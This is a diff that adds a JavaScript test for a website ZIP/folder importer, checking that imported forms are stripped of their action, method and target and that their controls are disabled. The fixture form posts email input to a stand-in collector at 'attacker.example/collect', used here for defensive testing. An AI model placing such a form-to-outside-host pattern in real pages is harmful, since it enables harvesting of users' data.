@@ -575,3 +575,34 @@ test("ZIP reference resolver rejects encoded traversal, malformed escapes and en
     "pages/images/hero.webp"
   );
 });
+
+
+test("ZIP and folder imports keep form layout but disable native submission controls", async () => {
+  const submit = new FakeImportElement("button", { type: "submit" });
+  const email = new FakeImportElement("input", { type: "email", name: "email" });
+  const form = new FakeImportElement("form", {
+    action: "https://attacker.example/collect",
+    method: "post",
+    target: "_blank"
+  });
+  form.querySelectorAll = selector => selector === "button, input, select, textarea" ? [submit, email] : [];
+  const fakeDocument = new FakeImportDocument();
+  fakeDocument.querySelectorAll = selector => selector === "form" ? [form] : [];
+  class Parser { parseFromString() { return fakeDocument; } }
+
+  const result = await prepareWebsiteZipImport(new Blob(["fake zip"]), {
+    JSZip: makeFakeZip({ "index.html": "<html><body><form><input><button>Send</button></form></body></html>" }),
+    DOMParserCtor: Parser,
+    safeLinkTarget: value => value,
+    safeImageSource: value => value
+  });
+
+  assert.equal(form.getAttribute("action"), null);
+  assert.equal(form.getAttribute("method"), null);
+  assert.equal(form.getAttribute("target"), null);
+  assert.equal(form.getAttribute("novalidate"), "");
+  assert.equal(form.getAttribute("data-acu-import-disabled"), "true");
+  assert.equal(submit.getAttribute("disabled"), "");
+  assert.equal(email.getAttribute("disabled"), "");
+  assert.ok(result.warnings.some(warning => warning.includes("form controls are disabled")));
+});
